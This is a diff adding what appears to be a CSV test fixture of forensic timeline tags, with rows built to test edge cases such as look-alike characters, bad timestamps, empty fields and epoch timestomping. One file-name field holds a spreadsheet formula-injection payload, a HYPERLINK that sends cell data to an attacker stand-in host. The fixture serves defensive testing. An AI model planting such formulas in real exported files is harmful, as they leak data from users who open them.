@@ -1,0 +1,11 @@
+Tag Name,Date/Time,Artifact Type,Data Source,Source File,Comment
+usb_exfil,2015-03-24 13:58:00,USB Device Attached,PC,RM#2,normal row
+usb_exfil,2015-03-24 14:01:00,Deleted File (USB #2),RM#2,=HYPERLINK("http://evil.example/?x="&A1;"click"),formula injection in file name
+usb_exfiI,2015-03-24 14:02:00,Recent Documents (LNK),PC,F:\project.lnk,capital I instead of l
+usb_еxfil,2015-03-24 14:02:00,Recent Documents (LNK),PC,F:\project.lnk,Cyrillic e look-alike
+cloud_exfil,24/03/2015 2pm,Web History,PC,drive.google.com,unreadable time format
+,2015-03-24 14:03:00,Web History,PC,drive.google.com,empty tag
+cd_exfil,2015-03-24 20:44:00,,PC,Burn folder,no artifact source
+file_wipe,1970-01-01 00:00:00,Prefetch,PC,ERASERL.EXE-*.pf,timestomped to epoch
+mail_delete,2015-03-25 15:00:00,Email Messages,PC,outlook.ost,@SUM(1+1) in comment
+USB_EXFIL ,2015-03-24 14:05:00,Shell Bags,PC,F:\,upper case + trailing space (should normalize)
